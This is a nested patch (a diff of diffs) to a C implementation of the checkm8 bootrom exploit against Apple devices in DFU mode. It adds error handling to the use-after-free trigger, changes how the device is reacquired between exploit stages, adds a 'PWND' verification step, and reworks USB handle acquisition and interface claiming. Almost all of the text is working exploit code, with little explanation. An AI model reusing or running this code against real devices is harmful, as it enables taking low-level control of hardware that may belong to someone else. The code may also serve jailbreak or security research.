@@ -1,5 +1,5 @@
 diff --git a/exploit.c b/exploit.c
-index bde417f..76b9fc9 100755
+index bde417f..0397f0d 100755
 --- a/exploit.c
 +++ b/exploit.c
 @@ -3,11 +3,17 @@
@@ -20,7 +20,7 @@ index bde417f..76b9fc9 100755
  #ifdef DEBUG
  #define debug(x, args...) printf("[DEBUG] "x"\n", ##args)
  #else
-@@ -210,7 +216,215 @@ int get_exploit_configuration(uint16_t cpid, uint16_t* large_leak, uint16_t* hol
+@@ -210,7 +216,236 @@ int get_exploit_configuration(uint16_t cpid, uint16_t* large_leak, uint16_t* hol
      }
  }
  
@@ -69,7 +69,7 @@ index bde417f..76b9fc9 100755
 +}
 +
 +
-+static usb_device_t acquire_dfu_handle_8947(double timeout_sec) {
++static usb_device_t acquire_dfu_handle_8947(double timeout_sec, int read_serial) {
 +    struct timespec t0, t1;
 +    clock_gettime(CLOCK_MONOTONIC, &t0);
 +    double elapsed = 0.0;
@@ -77,7 +77,7 @@ index bde417f..76b9fc9 100755
 +    char non_dfu_msg[200] = "";
 +    int rebind_done = 0;
 +    while(elapsed < timeout_sec) {
-+        usb_device_t d = usb_get_device_handle();
++        usb_device_t d = usb_get_device_handle_ex(read_serial, 0);
 +        if(d) {
 +            if(usb_is_dfu(d)) return d;
 +            snprintf(non_dfu_msg, sizeof(non_dfu_msg), "FOUND Apple device but it is NOT in DFU mode (serial: %.80s) - put it in DFU mode!", d->serial);
@@ -85,7 +85,7 @@ index bde417f..76b9fc9 100755
 +        }
 +        if(elapsed > 5.0 && !rebind_done) {
 +            rebind_done = 1;
-+            usb_hub_port_rebind_8947(d);
++            usb_log_ts("DFU reacquisition is taking longer than 5s; not power-cycling mid-exploit because that can destroy post-UaF state.");
 +        }
 +        usleep(2000);
 +        clock_gettime(CLOCK_MONOTONIC, &t1);
@@ -100,26 +100,32 @@ index bde417f..76b9fc9 100755
 +    return NULL;
 +}
 +
-+static usb_device_t reacquire_dfu_clean_8947(usb_device_t old_dev, double timeout_sec) {
++static usb_device_t reacquire_dfu_clean_8947(usb_device_t old_dev, double timeout_sec, int read_serial) {
 +    if(old_dev) usb_close(old_dev);
 +    usb_log_ts("Released old USB handle; scanning for newly enumerated DFU device...");
-+    return acquire_dfu_handle_8947(timeout_sec);
++    return acquire_dfu_handle_8947(timeout_sec, read_serial);
 +}
 +
 +static struct libusb_transfer* g_uaf_tr_8947 = NULL;
 +static unsigned char* g_uaf_buf_8947 = NULL;
 +
-+static void uaf_trigger_8947(usb_device_t device) {
++static int uaf_trigger_8947(usb_device_t device) {
 +    if(!g_uaf_tr_8947) g_uaf_tr_8947 = libusb_alloc_transfer(0);
 +    if(!g_uaf_buf_8947) g_uaf_buf_8947 = malloc(8 + 0x800);
 +    if(!g_uaf_tr_8947 || !g_uaf_buf_8947) {
 +        usb_log_ts("ERROR: failed to allocate UaF transfer buffers.");
-+        return;
++        return -1;
 +    }
 +    memset(g_uaf_buf_8947 + 8, 'A', 0x800);
 +    libusb_fill_control_setup(g_uaf_buf_8947, 0x21, 1, 0, 0, 0x800);
 +    libusb_fill_control_transfer(g_uaf_tr_8947, device->handle, g_uaf_buf_8947, NULL, NULL, 0);
 +    int sret = libusb_submit_transfer(g_uaf_tr_8947);
++    if(sret != 0) {
++        char err[160];
++        snprintf(err, sizeof(err), "ERROR: UaF submit failed: %d (%s); aborting before DFU_CLRSTATUS.", sret, libusb_error_name(sret));
++        usb_log_ts(err);
++        return sret;
++    }
 +    // Match axi0mX ipwndfu: do NOT wait for URB completion; cancel immediately and do NOT run libusb_handle_events loop
 +    struct timespec a, b;
 +    clock_gettime(CLOCK_MONOTONIC, &a);
@@ -132,6 +138,16 @@ index bde417f..76b9fc9 100755
 +    char m[200];
 +    snprintf(m, sizeof(m), "UaF async transfer submitted (ret=%d) and cancelled immediately (cancel_ret=%d) without handle_events wait.", sret, cret);
 +    usb_log_ts(m);
++    if(cret == LIBUSB_ERROR_NOT_FOUND) {
++        usb_log_ts("UaF cancel returned NOT_FOUND: transfer already completed or cancelled; continuing to independent PWND verification.");
++        return 0;
++    }
++    if(cret != 0) {
++        snprintf(m, sizeof(m), "ERROR: UaF cancel failed: %d (%s).", cret, libusb_error_name(cret));
++        usb_log_ts(m);
++        return cret;
++    }
++    return 0;
 +}
 +
 +static usb_device_t checkm8_exploit_8947_exact(usb_device_t device) {
@@ -158,18 +174,23 @@ index bde417f..76b9fc9 100755
 +
 +    usb_log_ts("Stage 2/6: USB reset and clean re-acquire...");
 +    usb_reset(device);
-+    device = reacquire_dfu_clean_8947(device, 6.0);
++    device = reacquire_dfu_clean_8947(device, 6.0, 1);
 +    if(!device) { usb_log_ts("ERROR: device did not reappear after groom reset."); free(payload); return NULL; }
 +
 +    usb_log_ts("Stage 3/6: Triggering UaF (async 0x21/1 cancel + immediate 0x21/4)...");
-+    uaf_trigger_8947(device);
++    int uaf_ret = uaf_trigger_8947(device);
++    if(uaf_ret != 0) {
++        usb_log_ts("ERROR: aborting exploit because UaF trigger failed.");
++        free(payload);
++        return NULL;
++    }
 +    libusb_control_transfer(device->handle, 0x21, 4, 0, 0, NULL, 0, 0);
 +    // Release old handle BEFORE 0.5s settle sleep (matches ipwndfu release_device then time.sleep(0.5))
 +    usb_close(device);
 +    device = NULL;
 +    usb_log_ts("Released USB handle after UaF; settling 0.5s before reopening...");
 +    usleep(500000);
-+    device = acquire_dfu_handle_8947(25.0);
++    device = acquire_dfu_handle_8947(25.0, 0);
 +    if(!device) {
 +        usb_log_ts("ERROR: device did not re-enumerate after UaF. ACTION: unplug micro-USB for 3s and plug back in, then retry.");
 +        free(payload);
@@ -195,10 +216,10 @@ index bde417f..76b9fc9 100755
 +
 +    usb_log_ts("Stage 5/6: Final USB reset and reopening DFU handle...");
 +    usb_reset(device);
-+    device = reacquire_dfu_clean_8947(device, 8.0);
++    device = reacquire_dfu_clean_8947(device, 8.0, 1);
 +    if(!device) {
 +        log_ts("Retrying USB scan after final reset...");
-+        device = acquire_dfu_handle_8947(15.0);
++        device = acquire_dfu_handle_8947(15.0, 1);
 +    }
 +
 +    usb_log_ts("Stage 6/6: Verifying PWND in device serial string...");
@@ -206,7 +227,7 @@ index bde417f..76b9fc9 100755
 +    clock_gettime(CLOCK_MONOTONIC, &t0);
 +    double elapsed = 0.0, last_log = -2.0;
 +    while(elapsed < 20.0) {
-+        if(!device) device = acquire_dfu_handle_8947(1.0);
++        if(!device) device = acquire_dfu_handle_8947(1.0, 1);
 +        if(device) {
 +            if(usb_is_pwned_dfu(device)) {
 +                char sbuf[340];
@@ -236,7 +257,7 @@ index bde417f..76b9fc9 100755
      LOG("*** based on checkm8 exploit by axi0mX\n");
      LOG("**  pwned dfu for 32-bit devices based on belladonna by synackuk\n");
      LOG("**  improved by dora2_yururi\n");
-@@ -409,24 +623,65 @@ usb_device_t checkm8_exploit(usb_device_t device) {
+@@ -409,24 +644,65 @@ usb_device_t checkm8_exploit(usb_device_t device) {
      default_prog_cb(prog); // 98%
  
  #ifndef __APPLE__
@@ -307,7 +328,7 @@ index bde417f..76b9fc9 100755
      
      default_prog_cb(prog); // 100%
      debug("device is now in pwned DFU mode");
-@@ -1072,6 +1327,8 @@ void usage(char** argv) {
+@@ -1072,6 +1348,8 @@ void usage(char** argv) {
  }
  
  int main(int argc, char** argv) {
@@ -317,10 +338,14 @@ index bde417f..76b9fc9 100755
          char *end = NULL;
          uint64_t ecid = strtoull(argv[argc - 1], &end, 0);
 diff --git a/include/usb.h b/include/usb.h
-index 6628aad..96a5b3c 100755
+index 6628aad..7421cb5 100755
 --- a/include/usb.h
 +++ b/include/usb.h
-@@ -24,6 +24,9 @@ typedef struct usb_device_t{
+@@ -21,9 +21,13 @@
+ typedef struct usb_device_t{
+     libusb_device_handle* handle;
+     int mode;
++    int claimed_interface;
      unsigned char serial[256];
  }* usb_device_t;
  
@@ -330,8 +355,16 @@ index 6628aad..96a5b3c 100755
  void usb_init();
  void usb_set_ecid(uint64_t ecid);
  void usb_exit();
+@@ -41,6 +45,7 @@ uint16_t usb_get_cpid(usb_device_t device);
+ int usb_get_bdid(usb_device_t device);
+ char* usb_get_identifier(usb_device_t device);
+ usb_device_t usb_get_device_handle();
++usb_device_t usb_get_device_handle_ex(int read_serial, int claim_interface);
+ void usb_close(usb_device_t device);
+ int usb_reset(usb_device_t device);
+ int usb_ctrl_transfer(usb_device_t device, uint8_t bm_request_type, uint8_t b_request, uint16_t w_value, uint16_t w_index, unsigned char *data, uint16_t w_length, unsigned int timeout);
 diff --git a/usb.c b/usb.c
-index 491e1b3..cf398b7 100755
+index 491e1b3..5229909 100755
 --- a/usb.c
 +++ b/usb.c
 @@ -3,7 +3,19 @@
@@ -438,9 +471,12 @@ index 491e1b3..cf398b7 100755
  void usb_init() {
      libusb_init(&usb_context);
  }
-@@ -102,73 +185,91 @@ int usb_is_dfu(usb_device_t device) {
+@@ -100,94 +183,160 @@ int usb_is_dfu(usb_device_t device) {
+     return device->mode == DFU_MODE;
+ }
  
- usb_device_t usb_get_device_handle() {
+-usb_device_t usb_get_device_handle() {
++usb_device_t usb_get_device_handle_ex(int read_serial, int claim_interface) {
      int ret;
 -    usb_device_t device = malloc(sizeof(struct usb_device_t));
 -    if(!device) {
@@ -468,6 +504,8 @@ index 491e1b3..cf398b7 100755
 -            if(libusb_open(usb_device, &device->handle) != 0) continue;
 -            memset(device->serial, 0, sizeof(device->serial));
 -            libusb_get_string_descriptor_ascii(device->handle, desc.iSerialNumber, device->serial, 255);
+-            char *field = strstr((char *)device->serial, "ECID:");
+-            if(selected_ecid && (!field || strtoull(field + 5, NULL, 16) != selected_ecid)) {
 +            usb_device_t device = calloc(1, sizeof(struct usb_device_t));
 +            if(!device) {
 +                break;
@@ -478,18 +516,20 @@ index 491e1b3..cf398b7 100755
 +                free(device);
 +                continue;
 +            }
-+            libusb_set_auto_detach_kernel_driver(device->handle, 1);
-+
-+            int sret = libusb_get_string_descriptor_ascii(device->handle, desc.iSerialNumber, device->serial, 255);
-+            if(sret <= 0 || device->serial[0] == '\0') {
-+                snprintf(usb_last_err, sizeof(usb_last_err), "Apple device found on bus but serial string read failed: ret=%d (%s)", sret, libusb_error_name(sret));
-+                libusb_close(device->handle);
-+                free(device);
-+                continue;
++            device->claimed_interface = -1;
++            if(read_serial) {
++                libusb_set_auto_detach_kernel_driver(device->handle, 1);
++                int sret = libusb_get_string_descriptor_ascii(device->handle, desc.iSerialNumber, device->serial, 255);
++                if(sret <= 0 || device->serial[0] == '\0') {
++                    snprintf(usb_last_err, sizeof(usb_last_err), "Apple device found on bus but serial string read failed: ret=%d (%s)", sret, libusb_error_name(sret));
++                    libusb_close(device->handle);
++                    free(device);
++                    continue;
++                }
 +            }
 +
-             char *field = strstr((char *)device->serial, "ECID:");
-             if(selected_ecid && (!field || strtoull(field + 5, NULL, 16) != selected_ecid)) {
++            char *field = read_serial ? strstr((char *)device->serial, "ECID:") : NULL;
++            if(read_serial && selected_ecid && (!field || strtoull(field + 5, NULL, 16) != selected_ecid)) {
                  libusb_close(device->handle);
 -                device->handle = NULL;
 +                free(device);
@@ -499,7 +539,7 @@ index 491e1b3..cf398b7 100755
 -            break;
 +
 +            device->mode = desc.idProduct;
-+            if(device->mode != DFU_MODE) {
++            if(read_serial && device->mode != DFU_MODE) {
 +                int active_cfg = -1;
 +                if(libusb_get_configuration(device->handle, &active_cfg) != 0 || active_cfg != 1) {
 +                    libusb_set_configuration(device->handle, 1);
@@ -507,22 +547,23 @@ index 491e1b3..cf398b7 100755
 +            }
 +            int claimed = 0;
 +            int cret = -999;
-+            if(device->mode == DFU_MODE) {
-+                // DFU: match axi0mX/ipwndfu acquire_device() exactly - open handle and use EP0,
-+                // no libusb_set_configuration / libusb_claim_interface, which can disturb the
-+                // exploit payload's DFU handler and make serial reads time out after upload.
++            if(!claim_interface || device->mode == DFU_MODE) {
++                // Open-only exploit reacquisition and reference DFU acquisition both avoid
++                // configuration/claim operations on EP0.
 +                claimed = 1;
 +            } else if(device->mode > RECOVERY_MODE_2) {
 +                cret = libusb_claim_interface(device->handle, 1);
 +                if(cret == 0) {
 +                    libusb_set_interface_alt_setting(device->handle, 1, 1);
 +                    claimed = 1;
++                    device->claimed_interface = 1;
 +                }
 +            }
 +            else {
 +                cret = libusb_claim_interface(device->handle, 0);
 +                if(cret == 0) {
 +                    claimed = 1;
++                    device->claimed_interface = 0;
 +                }
 +            }
 +            if(!claimed) {
@@ -577,10 +618,26 @@ index 491e1b3..cf398b7 100755
 -    }
 -    return device;
 +    return NULL;
++}
++
++usb_device_t usb_get_device_handle() {
++    return usb_get_device_handle_ex(1, 1);
  }
  
  void usb_close(usb_device_t device) {
-@@ -186,8 +287,52 @@ void usb_close(usb_device_t device) {
+     if(!device) {
+         return;
+     }
+-    if(device->mode > RECOVERY_MODE_2) {
+-        libusb_release_interface(device->handle, 1);
+-    }
+-    else {
+-        libusb_release_interface(device->handle, 0);
++    if(device->claimed_interface >= 0) {
++        libusb_release_interface(device->handle, device->claimed_interface);
+     }
+     libusb_close(device->handle);
+     free(device);
  }
  
  int usb_reset(usb_device_t device) {
@@ -633,7 +690,7 @@ index 491e1b3..cf398b7 100755
  }
  
  int usb_get_status(usb_device_t device) {
-@@ -363,20 +508,28 @@ int usb_async_ctrl_transfer(usb_device_t device, uint8_t bm_request_type, uint8_
+@@ -363,20 +512,25 @@ int usb_async_ctrl_transfer(usb_device_t device, uint8_t bm_request_type, uint8_
  }
  
  usb_device_t usb_reconnect(usb_device_t device, float wait) {
@@ -666,6 +723,5 @@ index 491e1b3..cf398b7 100755
      }
      return NULL;
  }
- 
- 
-+
+-
+-
